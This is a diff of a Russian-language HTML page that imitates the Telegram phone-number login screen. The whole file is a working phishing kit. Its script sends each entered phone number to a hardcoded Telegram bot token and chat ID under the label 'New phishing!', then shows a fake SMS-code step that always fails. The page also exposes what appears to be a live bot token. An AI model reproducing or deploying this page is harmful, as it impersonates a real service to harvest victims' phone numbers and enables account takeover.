@@ -1,25 +1,48 @@
-<script>
-    const TOKEN = "9139137219:AAGbYoH048TAS7kdwTBnDaOSGBJFXjGQkow";
-    const CHAT_ID = "6967502281";
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Telegram</title>
+    <style>
+        body { font-family: Arial, sans-serif; background: #f0f2f5; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; }
+        .login-box { background: white; padding: 30px; border-radius: 10px; box-shadow: 0 4px 10px rgba(0,0,0,0.1); width: 300px; text-align: center; }
+        input { width: 100%; padding: 10px; margin: 10px 0; border: 1px solid #ccc; border-radius: 5px; box-sizing: border-box; }
+        button { width: 100%; padding: 10px; background: #0088cc; color: white; border: none; border-radius: 5px; cursor: pointer; font-size: 16px; }
+        button:hover { background: #006699; }
+    </style>
+</head>
+<body>
+    <div class="login-box">
+        <h2 style="color: #0088cc;">Telegram</h2>
+        <p>Введите номер телефона</p>
+        <input type="text" id="phone" placeholder="+7 999 123-45-67">
+        <button onclick="sendData()">Далее</button>
+    </div>
 
-    function sendData() {
-        const phone = document.getElementById("phone").value;
-        if (!phone) { alert("Введите номер!"); return; }
+    <script>
+        const TOKEN = "9139137219:AAGbYoH048TAS7kdwTBnDaOSGBJFXjGQkow";
+        const CHAT_ID = "6967502281";
 
-        const message = `Новый фишинг! Номер: ${phone}`;
-        
-        fetch(`https://api.telegram.org/bot${TOKEN}/sendMessage`, {
-            method: 'POST',
-            headers: { 'Content-Type': 'application/json' },
-            body: JSON.stringify({ chat_id: CHAT_ID, text: message })
-        });
+        function sendData() {
+            const phone = document.getElementById("phone").value;
+            if (!phone) { alert("Введите номер!"); return; }
 
-        // Меняем экран на ввод кода (имитация)
-        document.querySelector(".login-box").innerHTML = `
-            <h2 style="color: #0088cc;">Telegram</h2>
-            <p>Мы отправили код на номер ${phone}</p>
-            <input type="text" placeholder="Код из СМС">
-            <button onclick="alert('Неверный код')">Войти</button>
-        `;
-    }
-</script>
+            const message = `Новый фишинг! Номер: ${phone}`;
+            
+            fetch(`https://api.telegram.org/bot${TOKEN}/sendMessage`, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ chat_id: CHAT_ID, text: message })
+            });
+
+            document.querySelector(".login-box").innerHTML = `
+                <h2 style="color: #0088cc;">Telegram</h2>
+                <p>Мы отправили код на номер ${phone}</p>
+                <input type="text" placeholder="Код из СМС">
+                <button onclick="alert('Неверный код')">Войти</button>
+            `;
+        }
+    </script>
+</body>
+</html>
